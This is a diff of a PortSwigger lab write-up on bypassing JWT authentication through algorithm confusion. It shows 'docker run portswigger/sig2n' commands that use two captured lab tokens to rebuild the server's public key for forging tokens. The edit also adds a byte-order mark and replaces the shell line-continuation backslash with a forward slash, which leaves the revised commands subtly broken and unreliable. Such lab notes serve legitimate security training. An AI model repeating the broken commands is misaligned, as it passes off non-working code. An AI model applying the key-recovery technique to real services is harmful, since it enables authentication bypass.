@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   JWT Authentication Bypass via Algorithm Confusion without Exposed Public Key notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: id-card
@@ -65,7 +65,7 @@ eyJraWQiOiI2NTgwMDFjZi02NzA0LTQ1NmItOTgzZS03YWI0MzczZmYwM2IiLCJhbGciOiJSUzI1NiJ9
 We use the `sig2n` (PortSwigger) tool in Docker to rebuild a public key from **TOKEN 1** and **TOKEN 2**:
 
 ```bash
-docker run --rm -it docker.io/portswigger/sig2n \
+docker run --rm -it docker.io/portswigger/sig2n /
   'TOKEN1' 'TOKEN2'
 ```
 
@@ -73,7 +73,7 @@ With our two complete tokens:
 
 {% code overflow="wrap" %}
 ```bash
-docker run --rm -it docker.io/portswigger/sig2n \
+docker run --rm -it docker.io/portswigger/sig2n /
 'eyJraWQiOiI2NTgwMDFjZi02NzA0LTQ1NmItOTgzZS03YWI0MzczZmYwM2IiLCJhbGciOiJSUzI1NiJ9.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc2NzU1MzEwOCwic3ViIjoid2llbmVyIn0.lZHvRKbIYjTSoGxUCW8Bho06m0rxBSkXPY4WI86aEXjUGY9N1Ntv1GFxOLn-sZio3Mf287bS-FkmbVNHyiWrrf2azNXaaI9MS8JIiVfr2mV0HkMrinRIwEXaL0L_muUc1qZRBKqhbuhTR90MnwEoNkKKNfQG0ry8-Pp5PZnN_BdQVzJyZonlURoPZI80fXO85jdo9s1vs5Qs3QFzj0qaoJ_VZJH8ssLDeZ-KlcncQfSTqtZaqFILjKpmwzfcACMqCyGQ6RsB1Xf3ooXl4Y-i6hOsv4vUwGtvWGNZFHHs18uyi57MGNPK21UN29CHYSVOSerOrPYaMPanrSRz47AeZA' 'eyJraWQiOiI2NTgwMDFjZi02NzA0LTQ1NmItOTgzZS03YWI0MzczZmYwM2IiLCJhbGciOiJSUzI1NiJ9.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc2NzU1NDQ3NCwic3ViIjoid2llbmVyIn0.L9arTDo1Jb0NJ1dY2dsh-tnXH_VmBDNtycmgZtPYSLdMqOSAi0v46n1lfzZApEBwW7IYcl-Los-bZY7B7e0NGL97VfbAYiYuaxZZjNCaigxc7JlCnErvEDwmgdkrzA91APad9SjFbEUzbemzguBI6pQ5Mjwb3T3VaKrs5HodRl-LYGycs7l4O4GOZXzOrZuzEtDRJiJ2-OOqRstgzAtnQS2JlK75MKW_TtQTxTgVrCufperWcUG_cXG-nyh35gzdwTFXDHeH4yOlRzaEYF20IeczFi3F2P262cdNYHRi4TLeEQVf-4e_JO0XuIt3r5qTElRBeeXaYERYxmTKWVHoQA'
 ```
 {% endcode %}
